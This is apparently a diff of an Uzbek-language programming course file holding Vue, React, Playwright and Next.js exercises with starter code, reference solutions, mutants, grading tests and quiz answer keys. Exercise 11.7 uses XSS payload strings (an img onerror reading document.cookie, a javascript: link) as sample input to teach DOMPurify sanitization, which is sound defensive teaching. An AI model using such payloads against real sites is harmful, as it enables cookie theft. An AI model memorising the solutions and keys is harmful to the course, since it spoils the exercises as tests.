+  ;(async () => { const r = await fetch(`/api/projects/${id}/tasks`); tasks.value = await r.json(); if (!r.ok) error.value = new Error('HTTP ' + r.status); pending.value = false })()
+  return { tasks, error, pending }
+}
+--- mutant: xato jim yutiladi
+function useProjectTasks(id) {
+  const tasks = Vue.ref([]), error = Vue.ref(null), pending = Vue.ref(true)
+  ;(async () => { try { const r = await fetch(`/api/projects/${id}/tasks`); if (r.ok) tasks.value = await r.json() } finally { pending.value = false } })()
+  return { tasks, error, pending }
+}
+--- mutant: xatoda spinner abadiy aylanadi
+function useProjectTasks(id) {
+  const tasks = Vue.ref([]), error = Vue.ref(null), pending = Vue.ref(true)
+  ;(async () => { try { const r = await fetch(`/api/projects/${id}/tasks`); if (!r.ok) throw new Error('HTTP ' + r.status); tasks.value = await r.json(); pending.value = false } catch (e) { error.value = e } })()
+  return { tasks, error, pending }
+}
+--- mutant: muvaffaqiyatda ham ro‘yxat bo‘sh
+function useProjectTasks(id) {
+  const tasks = Vue.ref([]), error = Vue.ref(null), pending = Vue.ref(true)
+  ;(async () => { try { const r = await fetch(`/api/projects/${id}/tasks`); if (!r.ok) throw new Error('HTTP ' + r.status) } catch (e) { error.value = e } finally { pending.value = false } })()
+  return { tasks, error, pending }
+}
+--- starter
+afterEach(() => server.resetHandlers())
+
+test('server 500: error to‘ladi, ro‘yxat bo‘sh', async () => {
+  // TODO: server.use(...) bilan 500 javob bering
+  const { tasks, error, pending } = useProjectTasks('p1')
+  await flushPromises()
+  // TODO: tekshiruvlar
+})
+--- solution
+afterEach(() => server.resetHandlers())
+
+test('server 500: error to‘ladi, ro‘yxat bo‘sh, yuklanish tugaydi', async () => {
+  server.use(http.get('/api/projects/:id/tasks', () => HttpResponse.json({ message: 'boom' }, { status: 500 })))
+  const { tasks, error, pending } = useProjectTasks('p1')
+  await flushPromises()
+  expect(error.value).toBeTruthy()
+  expect(tasks.value).toEqual([])
+  expect(pending.value).toBe(false)
+})
+test('muvaffaqiyat: vazifalar keladi, error yo‘q', async () => {
+  const { tasks, error } = useProjectTasks('p1')
+  await flushPromises()
+  expect(tasks.value).toEqual([{ id: 't1', title: 'Deploy' }])
+  expect(error.value).toBe(null)
+})
+
+=== 10.6
+mode: tests
+lang: js
+libs: vue
+minTests: 2
+--- note
+Siz <b>testlarni</b> yozasiz. <code>useBoard()</code> → <code>{ tasks, moveTask(id, status) }</code>. <code>moveTask</code> statusni darhol o‘zgartiradi (javobni kutmaydi), server 409 bersa — eski holatga qaytaradi va xatoni (<code>statusCode: 409</code>) tashlaydi. Boshida <code>t1</code> — <code>in_progress</code>. Ikkala holatni tekshiring.
+--- globals
+@include msw
+server.base = [http.patch('/api/tasks/:id', () => HttpResponse.json({ ok: true }))]
+--- impl
+function useBoard() {
+  const tasks = Vue.ref([{ id: 't1', status: 'in_progress' }])
+  async function moveTask(id, status) {
+    const t = tasks.value.find(x => x.id === id), old = t.status
+    t.status = status
+    const r = await fetch('/api/tasks/' + id, { method: 'PATCH', body: JSON.stringify({ status }) })
+    if (!r.ok) { t.status = old; throw Object.assign(new Error('Conflict'), { statusCode: r.status }) }
+  }
+  return { tasks, moveTask }
+}
+--- mutant: javobni kutib, keyin o‘zgartiradi (optimistic emas)
+function useBoard() {
+  const tasks = Vue.ref([{ id: 't1', status: 'in_progress' }])
+  async function moveTask(id, status) {
+    const t = tasks.value.find(x => x.id === id)
+    const r = await fetch('/api/tasks/' + id, { method: 'PATCH', body: JSON.stringify({ status }) })
+    if (!r.ok) throw Object.assign(new Error('Conflict'), { statusCode: r.status })
+    t.status = status
+  }
+  return { tasks, moveTask }
+}
+--- mutant: 409 da orqaga qaytmaydi
+function useBoard() {
+  const tasks = Vue.ref([{ id: 't1', status: 'in_progress' }])
+  async function moveTask(id, status) {
+    const t = tasks.value.find(x => x.id === id)
+    t.status = status
+    const r = await fetch('/api/tasks/' + id, { method: 'PATCH', body: JSON.stringify({ status }) })
+    if (!r.ok) throw Object.assign(new Error('Conflict'), { statusCode: r.status })
+  }
+  return { tasks, moveTask }
+}
+--- mutant: eski holat o‘rniga doim “todo” ga qaytaradi
+function useBoard() {
+  const tasks = Vue.ref([{ id: 't1', status: 'in_progress' }])
+  async function moveTask(id, status) {
+    const t = tasks.value.find(x => x.id === id)
+    t.status = status
+    const r = await fetch('/api/tasks/' + id, { method: 'PATCH', body: JSON.stringify({ status }) })
+    if (!r.ok) { t.status = 'todo'; throw Object.assign(new Error('Conflict'), { statusCode: r.status }) }
+  }
+  return { tasks, moveTask }
+}
+--- mutant: xatoni yutib yuboradi
+function useBoard() {
+  const tasks = Vue.ref([{ id: 't1', status: 'in_progress' }])
+  async function moveTask(id, status) {
+    const t = tasks.value.find(x => x.id === id), old = t.status
+    t.status = status
+    const r = await fetch('/api/tasks/' + id, { method: 'PATCH', body: JSON.stringify({ status }) })
+    if (!r.ok) t.status = old
+  }
+  return { tasks, moveTask }
+}
+--- starter
+afterEach(() => server.resetHandlers())
+
+test('muvaffaqiyat: status darhol o‘zgaradi', async () => {
+  const { tasks, moveTask } = useBoard()
+  const p = moveTask('t1', 'done')
+  // TODO: await’dan OLDIN tekshiring
+  await p
+  // TODO: keyin ham
+})
+
+test('konflikt (409): eski holatga qaytadi', async () => {
+  server.use(http.patch('/api/tasks/:id', () => HttpResponse.json({}, { status: 409 })))
+  // TODO: await expect(...).rejects.toMatchObject({ statusCode: 409 })
+})
+--- solution
+afterEach(() => server.resetHandlers())
+
+test('muvaffaqiyat: status darhol o‘zgaradi', async () => {
+  const { tasks, moveTask } = useBoard()
+  const p = moveTask('t1', 'done')
+  expect(tasks.value[0].status).toBe('done')
+  await p
+  expect(tasks.value[0].status).toBe('done')
+})
+
+test('konflikt (409): eski holatga qaytadi', async () => {
+  server.use(http.patch('/api/tasks/:id', () => HttpResponse.json({}, { status: 409 })))
+  const { tasks, moveTask } = useBoard()
+  await expect(moveTask('t1', 'done')).rejects.toMatchObject({ statusCode: 409 })
+  expect(tasks.value[0].status).toBe('in_progress')
+})
+
+=== 10.7
+mode: code
+lang: js
+--- note
+Bir xil test goh o‘tadi, goh yiqiladi: server har safar har xil vaqtda javob beradi. <code>saveTest</code> ni qat’iy kutishsiz yozing: <code>page.getByRole(rol, { name })</code> va qayta uringuvchi <code>await expect(locator).toHaveText(matn)</code>.
+--- prelude
+// Playwright’ning kichik modeli. Vaqt 10 baravar tez o‘tadi: 1000 ms ≈ 0,1 s
+const T = ms => sleep(ms / 10)
+function makePage({ latency, renamed, broken }) {
+  const el = document.createElement('div'), k = renamed ? 'ui-btn' : 'save', q = renamed ? 'ui-note' : 'toast'
+  el.innerHTML = `<button class="${k}">Saqlash</button><button>Bekor qilish</button><p class="${q}" role="status"></p>`
+  el.querySelector('button').onclick = () => T(latency).then(() => { el.querySelector('p').textContent = broken ? 'Xatolik' : 'Saqlandi' })
+  const need = f => { const x = f(); if (!x) throw new Error('Element topilmadi'); return x }
+  const loc = f => ({ __loc: true, get: f, click: async () => need(f).click(), textContent: async () => need(f).textContent })
+  const css = s => loc(() => el.querySelector(s))
+  return {
+    locator: css, click: s => css(s).click(), textContent: s => css(s).textContent(), waitForTimeout: T,
+    getByRole: (role, o = {}) => loc(() => [...el.querySelectorAll(role === 'button' ? 'button' : `[role="${role}"]`)].find(e => !o.name || e.textContent === o.name)),
+    getByText: t => loc(() => [...el.querySelectorAll('*')].find(e => e.textContent === t)),
+  }
+}
+const expect = v => (v && v.__loc ? { async toHaveText(t) { let last; for (let i = 0; i < 100; i++) { last = v.get()?.textContent; if (last === t) return; await T(50) } throw new Error(`5 soniya kutildi: “${t}” o‘rniga “${last}”`) } } : window.expect(v))
+const attempt = async (fn, o) => { const t0 = performance.now(); let ok = true, why = ''; try { await fn(makePage(o)) } catch (e) { ok = false; why = e.message } return { ok, why, ms: Math.round((performance.now() - t0) * 10) } }
+--- starter
+async function saveTest(page) {
+  await page.click('.save')
+  await page.waitForTimeout(1000)
+  expect(await page.textContent('.toast')).toBe('Saqlandi')
+}
+
+for (const latency of [100, 700, 1300, 2500]) {
+  const r = await attempt(saveTest, { latency })
+  console.log(`server ${latency} ms:`, r.ok ? 'o‘tdi' : 'YIQILDI', `(${r.ms} ms)`)
+}
+--- solution
+async function saveTest(page) {
+  await page.getByRole('button', { name: 'Saqlash' }).click()
+  await expect(page.getByRole('status')).toHaveText('Saqlandi')
+}
+
+for (const latency of [100, 700, 1300, 2500]) {
+  const r = await attempt(saveTest, { latency })
+  console.log(`server ${latency} ms:`, r.ok ? 'o‘tdi' : 'YIQILDI', `(${r.ms} ms)`)
+}
+--- tests
+const go = async o => { const r = await attempt(saveTest, o); if (!r.ok) throw new Error(r.why); return r }
+test('server sekin (2,5 s) bo‘lsa ham o‘tadi', async () => { await go({ latency: 1300 }); await go({ latency: 2500 }) })
+test('server tez bo‘lsa, bekorga kutmaydi', async () => { const r = await go({ latency: 100 }); if (r.ms > 700) throw new Error(`${r.ms} ms: qat’iy kutish qolgan`) })
+test('CSS klasslari qayta nomlansa ham o‘tadi', async () => { await go({ latency: 100, renamed: true }) })
+test('ilova haqiqatan buzilsa, yiqiladi', async () => { const r = await attempt(saveTest, { latency: 100, broken: true }); if (r.ok) throw new Error('Test xatoni sezmadi') })
+
+=== 10.8
+mode: quiz
+--- intro
+Playwright’da har test login sahifasidan o‘tmasin: bir marta kirib, holatni saqlaysiz.
+--- order
+`auth.setup.ts` ichidagi qadamlarni tartiblang.
+1. `await page.goto('/login')`
+2. `await page.getByLabel('Email').fill(process.env.E2E_EMAIL!)`
+2. `await page.getByLabel('Parol').fill(process.env.E2E_PASSWORD!)`
+3. `await page.getByRole('button', { name: 'Kirish' }).click()`
+4. `await expect(page).toHaveURL(/\/app/)` :: Busiz holat login tugamasdan saqlanib qolishi mumkin.
+5. `await page.context().storageState({ path: 'test/.auth/user.json' })`
+--- many
+`playwright.config.ts` da nima yoziladi?
++ `dependencies: ['setup']` :: Avval login loyihasi ishlaydi.
++ `use: { storageState: 'test/.auth/user.json' }` :: Har test tayyor sessiya bilan boshlanadi.
+- `retries: 10` :: Bu flaky testni yashiradi, login’ga aloqasi yo‘q.
+--- many
+Nima repo’ga tushmasligi kerak?
++ `test/.auth/user.json` :: Unda haqiqiy sessiya cookie’si bor: `.gitignore` ga qo‘shiladi.
++ Test foydalanuvchisining paroli :: CI secret’ida turadi.
+- `auth.setup.ts` :: Bu oddiy kod, u repo’da bo‘ladi.
+
+=== 10.10
+mode: quiz
+--- intro
+Jamoadoshingiz ikki test yozdi: `expect(wrapper.vm.isOpen).toBe(true)` va 400 qatorli snapshot.
+--- pick
+Birinchi testning muammosi nima?
++ Ichki holatni tekshiradi: nomi o‘zgarsa, ilova ishlab turgan bo‘lsa ham test yiqiladi :: Foydalanuvchi `isOpen` ni ko‘rmaydi, u oynani ko‘radi.
+- `toBe` o‘rniga `toEqual` kerak edi :: Boolean uchun ikkalasi bir xil.
+- Vue’da `vm` ga murojaat qilib bo‘lmaydi :: Bo‘ladi, shuning uchun bu xato tez-tez uchraydi.
+--- pick
+Uni qanday yozish kerak?
++ `expect(wrapper.find('[role="dialog"]').exists()).toBe(true)` :: Foydalanuvchi ko‘radigan natija: oyna ekranda.
+- `expect(wrapper.vm.$data.isOpen).toBe(true)` :: Baribir ichki holat.
+- `expect(wrapper.html()).toContain('isOpen')` :: O‘zgaruvchi nomi HTML’ga tushmaydi.
+--- pick
+400 qatorli snapshot nega yomon?
++ Uni hech kim o‘qimaydi, yiqilsa o‘ylamasdan yangilab qo‘yishadi :: Test o‘tadi, lekin hech narsani himoya qilmaydi.
+- Snapshot’lar sekin ishlaydi :: Tez ishlaydi. Muammo ma’nosida.
+- Snapshot faqat React’da ishlaydi :: Vitest’da ham bor.
+--- pick
+Snapshot qachon o‘rinli?
++ Kichik va barqaror natijada: `toMatchInlineSnapshot` :: Kutilgan qiymat testning o‘zida, bir qarashda ko‘rinadi.
+- Butun sahifa HTML’ida :: Har o‘zgarish uni buzadi.
+- Tasodifiy yoki vaqtga bog‘liq natijada :: Har ishga tushirishda boshqacha chiqadi.
+
+=== 11.1
+mode: quiz
+opts: Oddiy hisoblash yoki `useMemo` | `useEffect(fn, [dep])` | `useEffect` qaytargan funksiya | `value` + `onChange` | `createContext` + `use()` | `createPortal`
+--- intro
+Vue’dagi tushunchaning React’dagi mosini toping.
+--- pick
+`computed`
+= Oddiy hisoblash yoki `useMemo` :: Komponent har safar qayta ishlagani uchun ko‘pincha oddiy ifoda yetarli.
+~ `useEffect(fn, [dep])` :: Bu — `watch`. Qiymatni effekt bilan hisoblash ortiqcha render beradi.
+--- pick
+`watch`
+= `useEffect(fn, [dep])` :: Bog‘liqliklar qo‘lda yoziladi. Unutilsa, eski qiymat bilan ishlaydi.
+--- pick
+`onUnmounted`
+= `useEffect` qaytargan funksiya :: Tozalash komponent yopilganda ham, effekt qayta ishlashidan oldin ham chaqiriladi.
+--- pick
+`v-model`
+= `value` + `onChange` :: Ikki tomonlama bog‘lash qo‘lda yoziladi.
+--- pick
+`provide` / `inject`
+= `createContext` + `use()` :: Eski yozuvi — `useContext(Ctx)`.
+--- pick
+`<Teleport>`
+= `createPortal` :: Modal va toast’larni `body` ga chizish uchun.
+
+=== 11.2
+mode: code
+lang: jsx
+preview: yes
+--- note
+“Qo‘shish” bosilganda massivga yangi vazifa tushyapti, ekran esa o‘zgarmayapti. <code>add</code> ni tuzating.
+--- starter
+import { useState } from 'react'
+
+function App() {
+  const [tasks, setTasks] = useState(['Deploy'])
+
+  function add() {
+    tasks.push('Vazifa ' + (tasks.length + 1))
+    setTasks(tasks)
+    console.log('massivda:', tasks.length)
+  }
+
+  return (
+    <div>
+      <button onClick={add}>Qo‘shish</button>
+      <ul>{tasks.map(t => <li key={t}>{t}</li>)}</ul>
+    </div>
+  )
+}
+--- solution
+import { useState } from 'react'
+
+function App() {
+  const [tasks, setTasks] = useState(['Deploy'])
+
+  function add() {
+    // yangi massiv — yangi havola: React o‘zgarishni shundan biladi
+    setTasks(prev => [...prev, 'Vazifa ' + (prev.length + 1)])
+  }
+
+  return (
+    <div>
+      <button onClick={add}>Qo‘shish</button>
+      <ul>{tasks.map(t => <li key={t}>{t}</li>)}</ul>
+    </div>
+  )
+}
+--- tests
+test('bosilganda ro‘yxatda ko‘rinadi', async () => { const w = await render(<App />); await w.click('button'); expect(w.findAll('li').length).toBe(2); w.unmount() })
+test('uch marta bosilsa — uchta yangi vazifa', async () => { const w = await render(<App />); for (let i = 0; i < 3; i++) await w.click('button'); expect(w.findAll('li').map(x => x.textContent)).toEqual(['Deploy', 'Vazifa 2', 'Vazifa 3', 'Vazifa 4']); w.unmount() })
+test('bitta bosishda ketma-ket ikki qo‘shish ham yo‘qolmaydi', async () => { const w = await render(<App />); const b = w.find('button'); await w.act(() => { b.click(); b.click() }); expect(w.findAll('li').length).toBe(3); w.unmount() })
+
+=== 11.3
+mode: code
+lang: jsx
+preview: yes
+--- note
+Hisoblagich 1 da to‘xtab qoladi. Sababini toping va tuzating. Interval har soniyada qayta yaratilmasin, komponent yopilganda esa to‘xtasin.
+--- starter
+import { useEffect, useState } from 'react'
+
+function App() {
+  const [s, setS] = useState(0)
+
+  useEffect(() => {
+    const id = setInterval(() => setS(s + 1), 1000)
+    return () => clearInterval(id)
+  }, [])
+
+  return <p>O‘tdi: {s} soniya</p>
+}
+--- solution
+import { useEffect, useState } from 'react'
+
+function App() {
+  const [s, setS] = useState(0)
+
+  useEffect(() => {
+    // effekt bir marta ishlaydi, shuning uchun s doim 0; prev esa joriy qiymat
+    const id = setInterval(() => setS(prev => prev + 1), 1000)
+    return () => clearInterval(id)
+  }, [])
+
+  return <p>O‘tdi: {s} soniya</p>
+}
+--- tests
+const real = window.setInterval
+let made
+const start = async () => { vi.useFakeTimers(); made = 0; const f = window.setInterval; window.setInterval = (...a) => { made++; return f(...a) }; const w = await render(<App />); return w }
+afterEach(() => { vi.useRealTimers(); window.setInterval = real })
+test('3 soniyadan keyin — 3', async () => { const w = await start(); for (let i = 0; i < 3; i++) await w.act(() => vi.advanceTimersByTime(1000)); expect(w.text()).toContain('3 soniya'); w.unmount() })
+test('interval bir marta yaratiladi', async () => { const w = await start(); for (let i = 0; i < 4; i++) await w.act(() => vi.advanceTimersByTime(1000)); expect(made).toBe(1); w.unmount() })
+test('komponent yopilsa, interval to‘xtaydi', async () => { const w = await start(); w.unmount(); expect(vi.getTimerCount()).toBe(0) })
+
+=== 11.4
+mode: code
+lang: jsx
+preview: yes
+--- note
+Vue’dagi <code>TaskCard</code> ni React’ga ko‘chiring: props — <code>task</code>, <code>onStatusChange(id, status)</code> (emit o‘rnida) va <code>actions</code> (slot o‘rnida). Tugmaning ekran o‘quvchi uchun nomi: <code>Bajarildi deb belgilash</code>.
+--- starter
+import { useState } from 'react'
+
+// <article>
+//   <h3>{{ task.title }}</h3>
+//   <button aria-label="Bajarildi deb belgilash" @click="emit('status-change', task.id, 'done')">✓</button>
+//   <slot name="actions" />
+// </article>
+function TaskCard(props) {
+  return <article>TODO</article>
+}
+
+function App() {
+  const [task, setTask] = useState({ id: 't1', title: 'Deploy', status: 'todo' })
+  return (
+    <div>
+      <TaskCard task={task} onStatusChange={(id, status) => setTask({ ...task, status })} actions={<a href="#ochish">Ochish</a>} />
+      <p>Holat: {task.status}</p>
+    </div>
+  )
+}
+--- solution
+import { useState } from 'react'
+
+function TaskCard({ task, onStatusChange, actions }) {
+  return (
+    <article>
+      <h3>{task.title}</h3>
+      <button aria-label="Bajarildi deb belgilash" onClick={() => onStatusChange(task.id, 'done')}>✓</button>
+      {actions}
+    </article>
+  )
+}
+
+function App() {
+  const [task, setTask] = useState({ id: 't1', title: 'Deploy', status: 'todo' })
+  return (
+    <div>
+      <TaskCard task={task} onStatusChange={(id, status) => setTask({ ...task, status })} actions={<a href="#ochish">Ochish</a>} />
+      <p>Holat: {task.status}</p>
+    </div>
+  )
+}
+--- tests
+const t = { id: 't7', title: 'Hisobot', status: 'todo' }
+test('sarlavha ko‘rinadi', async () => { const w = await render(<TaskCard task={t} onStatusChange={() => {}} />); expect(w.find('h3').textContent).toBe('Hisobot'); w.unmount() })
+test('tugma id va yangi status bilan xabar beradi, chizilganda emas', async () => { const f = vi.fn(); const w = await render(<TaskCard task={t} onStatusChange={f} />); expect(f.mock.calls.length).toBe(0); await w.click('button[aria-label="Bajarildi deb belgilash"]'); expect(f.mock.calls).toEqual([['t7', 'done']]); w.unmount() })
+test('actions berilgan joyda chiqadi', async () => { const w = await render(<TaskCard task={t} onStatusChange={() => {}} actions={<i>amal</i>} />); expect(w.find('article i').textContent).toBe('amal'); w.unmount() })
+test('App’da holat almashadi', async () => { const w = await render(<App />); await w.click('button'); expect(w.text()).toContain('Holat: done'); w.unmount() })
+
+=== 11.5
+mode: code
+lang: jsx
+preview: yes
+--- note
+<code>useDebouncedValue(value, ms)</code> hook’ini yozing: qiymat <code>ms</code> davomida o‘zgarmasagina yangilansin. Yozib ko‘ring: “qidirilmoqda” har harfda emas, to‘xtaganingizda almashadi.
+--- starter
+import { useEffect, useState } from 'react'
+
+function useDebouncedValue(value, ms = 300) {
+  return value   // TODO
+}
+
+function App() {
+  const [q, setQ] = useState('')
+  const slow = useDebouncedValue(q, 300)
+  return (
+    <div>
+      <input value={q} onChange={e => setQ(e.target.value)} placeholder="Qidirish" />
+      <p>Qidirilmoqda: {slow || '—'}</p>
+    </div>
+  )
+}
+--- solution
+import { useEffect, useState } from 'react'
+
+function useDebouncedValue(value, ms = 300) {
+  const [debounced, setDebounced] = useState(value)
+  useEffect(() => {
+    const id = setTimeout(() => setDebounced(value), ms)
+    return () => clearTimeout(id)   // yangi harf kelsa, eski taymer bekor bo‘ladi
+  }, [value, ms])
+  return debounced
+}
+
+function App() {
+  const [q, setQ] = useState('')
+  const slow = useDebouncedValue(q, 300)
+  return (
+    <div>
+      <input value={q} onChange={e => setQ(e.target.value)} placeholder="Qidirish" />
+      <p>Qidirilmoqda: {slow || '—'}</p>
+    </div>
+  )
+}
+--- tests
+const seen = []
+const Probe = ({ v }) => { const d = useDebouncedValue(v, 300); if (seen.at(-1) !== d) seen.push(d); return <i>{d}</i> }
+beforeEach(() => { seen.length = 0; vi.useFakeTimers() })
+afterEach(() => vi.useRealTimers())
+test('darhol almashmaydi, 300 ms dan keyin almashadi', async () => { const w = await render(<Probe v="a" />); await w.rerender(<Probe v="ab" />); expect(w.text()).toBe('a'); await w.act(() => vi.advanceTimersByTime(300)); expect(w.text()).toBe('ab'); w.unmount() })
+test('tez yozilsa, oradagi harflar o‘tkazib yuboriladi', async () => { const w = await render(<Probe v="" />); for (const v of ['h', 'hi', 'his']) { await w.rerender(<Probe v={v} />); await w.act(() => vi.advanceTimersByTime(100)) } await w.act(() => vi.advanceTimersByTime(300)); expect(seen).toEqual(['', 'his']); w.unmount() })
+test('komponent yopilsa, taymer qolmaydi', async () => { const w = await render(<Probe v="a" />); await w.rerender(<Probe v="b" />); w.unmount(); expect(vi.getTimerCount()).toBe(0) })
+
+=== 11.6
+mode: quiz
+--- intro
+Nuxt’da `pages/projects/[id].vue` sahifasi `useFetch('/api/projects/' + id)` bilan ma’lumot yuklaydi. Uni Next.js App Router’ga ko‘chiramiz.
+--- fill
+Sahifa fayli qayerda bo‘ladi? :: app/…
+= app/projects/[id]/page.tsx
+* /^(src\/)?app\// :: App Router’da hamma sahifa `app/` ichida.
+* /projects\/\[id\]\// :: Dinamik qism — papka nomi: `[id]/`.
+* /\/page\.(t|j)sx?$/ :: Next.js’da sahifa fayli doim bitta nom bilan ataladi.
+--- pick
+Ma’lumot qayerda yuklanadi?
++ `async` Server Component ichida: `const project = await getProject(id)` :: Kod faqat serverda ishlaydi. Ruxsatni `getProject` ichida tekshirasiz.
+- `useEffect` ichida `fetch` bilan :: Ishlaydi, lekin brauzer avval bo‘sh sahifani oladi, keyin so‘raydi.
+- `getServerSideProps` da :: Bu — eski Pages Router usuli.
+--- pick
+Interaktiv qism (masalan, forma) qanday yoziladi?
++ Alohida faylda, boshida `'use client'` bilan :: Faqat shu qismning JS’i brauzerga ketadi.
+- Butun `page.tsx` ga `'use client'` qo‘yiladi :: Unda serverda yuklash ham, kichik bundle ham yo‘qoladi.
+- Server Component ichida `onClick` yoziladi :: Server Component hodisalarni bilmaydi, xato chiqadi.
+--- pick
+Yuklanish holatini qaysi fayl ko‘rsatadi?
++ `loading.tsx` :: Xato uchun esa `error.tsx`.
+- `suspense.tsx` :: Bunday maxsus fayl yo‘q, lekin `loading.tsx` ichkarida `<Suspense>` ga aylanadi.
+- `app.vue` :: Bu Nuxt’ning ildiz fayli.
+
+=== 11.7
+mode: code
+lang: jsx
+libs: dompurify
+preview: yes
+--- note
+<code>Comment</code> HTML’ni matn qilib ko‘rsatyapti. Uni HTML sifatida chizing, lekin tozalab: <code>DOMPurify.sanitize()</code> tayyor.
+--- starter
+function Comment({ html }) {
+  return <div className="comment">{html}</div>
+}
+
+function App() {
+  return <Comment html={'<b>Zo‘r ish!</b> <img src=x onerror="alert(document.cookie)">'} />
+}
+--- solution
+function Comment({ html }) {
+  return <div className="comment" dangerouslySetInnerHTML={{ __html: DOMPurify.sanitize(html) }} />
+}
+
+function App() {
+  return <Comment html={'<b>Zo‘r ish!</b> <img src=x onerror="alert(document.cookie)">'} />
+}
+--- tests
+test('formatlash ishlaydi', async () => { const w = await render(<Comment html="<b>Salom</b> <a href='https://x.uz'>sayt</a>" />); expect(w.find('b').textContent).toBe('Salom'); expect(w.find('a').getAttribute('href')).toBe('https://x.uz'); w.unmount() })
+test('onerror olib tashlangan', async () => { const w = await render(<Comment html="<img src=x onerror=alert(1)>" />); expect(w.html()).not.toContain('onerror'); w.unmount() })
+test('javascript: havolasi va <script> o‘tmaydi', async () => { const w = await render(<Comment html={'<a href="javascript:alert(1)">bos</a><script>1</' + 'script>'} />); expect(w.html()).not.toContain('javascript:'); expect(w.find('script')).toBe(null); w.unmount() })
+
+=== 11.8
+mode: code
+lang: js
+--- note
+Server Action — ommaviy <code>POST</code> endpoint: uni istalgan odam istalgan <code>id</code> bilan chaqira oladi. Himoyalang: sessiya (yo‘q bo‘lsa xato), <code>id</code> — UUID, vazifa shu odamning tashkilotiniki bo‘lsin.
+--- prelude
+let session = null
+const auth = async () => session
+const A1 = '11111111-1111-4111-8111-111111111111', B1 = '22222222-2222-4222-8222-222222222222'
+let rows = []
+const seed = () => { rows = [{ id: A1, title: 'Deploy', project: { orgId: 'A' } }, { id: B1, title: 'Begona', project: { orgId: 'B' } }] }
+const match = (r, w) => Object.entries(w).every(([k, v]) => (v && typeof v === 'object' ? r[k] && match(r[k], v) : r[k] === v))
+const db = { task: {
+  async findFirst({ where }) { return rows.find(r => match(r, where)) ?? null },
+  async findUnique({ where }) { return rows.find(r => match(r, where)) ?? null },
+  async delete({ where }) { const i = rows.findIndex(r => match(r, where)); if (i < 0) throw new Error('Record to delete does not exist.'); return rows.splice(i, 1)[0] },
+  async deleteMany({ where }) { const n = rows.length; rows = rows.filter(r => !match(r, where)); return { count: n - rows.length } },
+} }
+seed()
+--- starter
+import { z } from 'zod'
+
+// 'use server'
+async function deleteTask(id) {
+  await db.task.delete({ where: { id } })
+}
+
+// Kirmagan odam, boshqa tashkilotning vazifasi:
+await deleteTask(B1)
+console.log('qoldi:', rows.map(r => r.title))
+--- solution
+import { z } from 'zod'
+
+// 'use server'
+async function deleteTask(id) {
+  const session = await auth()
+  if (!session) throw new Error('Tizimga kiring')
+
+  const taskId = z.uuid().parse(id)
+  const task = await db.task.findFirst({ where: { id: taskId, project: { orgId: session.orgId } } })
+  if (!task) throw new Error('Topilmadi')
+
+  await db.task.delete({ where: { id: task.id } })
+}
+
+try { await deleteTask(B1) } catch (e) { console.log(e.message) }
+console.log('qoldi:', rows.map(r => r.title))
+--- tests
+beforeEach(() => { seed(); session = { userId: 'ali', orgId: 'A' } })
+const fails = async id => { let ok = false; try { await deleteTask(id) } catch { ok = true } if (!ok) throw new Error('Xato chiqishi kerak edi') }
+test('kirmagan odam — xato, hech narsa o‘chmaydi', async () => { session = null; await fails(A1); expect(rows.length).toBe(2) })
+test('begona tashkilot vazifasi — xato, o‘chmaydi', async () => { await fails(B1); expect(rows.length).toBe(2) })
+test('id o‘rniga obyekt yoki matn — xato', async () => { await fails({ not: null }); await fails('salom'); expect(rows.length).toBe(2) })
+test('o‘z vazifasi o‘chadi', async () => { await deleteTask(A1); expect(rows.map(r => r.id)).toEqual([B1]) })
+
+=== 11.9
+mode: quiz
+--- intro
+Kompaniya: 5 kishilik jamoa, 3 nafari Vue biladi. Mahsulot — B2B CRM (login ortida). Hosting — o‘z serverlari, Docker.
+--- many
+Qaysi dalillar shu vaziyatda Nuxt foydasiga?
++ Jamoaning ko‘pchiligi Vue biladi :: O‘rganishga ketadigan vaqt tejaladi.
++ Nitro’ning Node preset’i Docker’da sodda ishlaydi :: Hech qaysi platformaga bog‘lanib qolmaysiz.
++ `routeRules` bilan `/app/**` ni SSR’siz qoldirsa bo‘ladi :: CRM login ortida, SEO kerak emas.
+- Vue React’dan mashhurroq :: Unday emas. Mashhurlik bu yerda dalil ham emas.
+- Next.js o‘z serverida ishlamaydi :: Ishlaydi (`output: 'standalone'`). Dalil noto‘g‘ri faktga tayanmasin.
+--- pick
+Qaysi xavfni ADR’da qayd etasiz?
++ React dasturchisini topish osonroq: kelajakda yollash qiyinlashishi mumkin :: Qarorning narxini ham yozish kerak, faqat foydasini emas.
+- Nuxt’da TypeScript yo‘q :: Bor va standart holatda yoqilgan.
+- Hech qanday xavf yo‘q :: Har qarorning narxi bor. ADR’da uni yashirsangiz, keyingi odam sababini tushunmaydi.
+
+=== 11.10
+mode: code
+lang: jsx
+preview: yes
+--- note
+To‘liq ism effekt bilan yig‘ilyapti: har o‘zgarishda ikki marta render bo‘ladi va bir lahza eski ism ko‘rinadi. Ortiqcha holat va effektni olib tashlang.
+--- prelude
+const seen = []   // har render’da ekranga chiqqan yozuv
+--- starter
+import { useEffect, useState } from 'react'
+
+function FullName({ first, last }) {
+  const [full, setFull] = useState('')
+  useEffect(() => setFull(first + ' ' + last), [first, last])
+  seen.push(full)
+  return <b>{full}</b>
+}
+
+function App() {
+  const [first, setFirst] = useState('Aziz')
+  return (
+    <div>
+      <input value={first} onChange={e => setFirst(e.target.value)} />
+      <p><FullName first={first} last="Karimov" /></p>
+    </div>
+  )
+}
+--- solution
+import { useState } from 'react'
+
+function FullName({ first, last }) {
+  const full = first + ' ' + last
+  seen.push(full)
+  return <b>{full}</b>
+}
+
+function App() {
+  const [first, setFirst] = useState('Aziz')
+  return (
+    <div>
+      <input value={first} onChange={e => setFirst(e.target.value)} />
+      <p><FullName first={first} last="Karimov" /></p>
+    </div>
+  )
+}
+--- tests
+beforeEach(() => { seen.length = 0 })
+test('birinchi render’dayoq to‘liq ism', async () => { const w = await render(<FullName first="Aziz" last="Karimov" />); expect(seen).toEqual(['Aziz Karimov']); expect(w.text()).toBe('Aziz Karimov'); w.unmount() })
+test('o‘zgarishda bitta render, eski ism ko‘rinmaydi', async () => { const w = await render(<FullName first="Aziz" last="Karimov" />); seen.length = 0; await w.rerender(<FullName first="Lola" last="Karimova" />); expect(seen).toEqual(['Lola Karimova']); w.unmount() })
+
+=== 12.1
+mode: quiz
+--- intro
+Loyihangizdagi `nuxt` haqida bilmoqchisiz. Buyruqlarni yozing.
+--- fill
+Loyihada aynan qaysi versiya o‘rnatilgan? :: pnpm …
+= pnpm list nuxt
+- /outdated/ :: Bu yangisi bor-yo‘qligini ko‘rsatadi. O‘rnatilgani uchun boshqa buyruq.
